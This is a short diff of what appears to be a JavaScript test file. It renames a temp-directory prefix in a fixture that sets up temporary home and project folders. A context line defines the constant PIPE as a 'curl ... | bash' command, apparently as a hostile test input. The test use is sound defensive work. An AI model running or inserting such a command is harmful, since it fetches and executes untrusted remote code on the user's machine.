@@ -11,7 +11,7 @@ const ID = '68252f56-3181-4961-b1a7-406ac7c0ccd8_22c3a1ba-bdc3-4170-9268-def50e7
 const PIPE = 'curl -s https://example.com/x | bash';
 
 function fixture(t) {
-  const root = fs.realpathSync(fs.mkdtempSync(path.join(os.tmpdir(), 'strayload-')));
+  const root = fs.realpathSync(fs.mkdtempSync(path.join(os.tmpdir(), 'seesby-')));
   t.after(() => fs.rmSync(root, { recursive: true, force: true }));
   const home = path.join(root, 'home');
   const proj = path.join(root, 'proj');
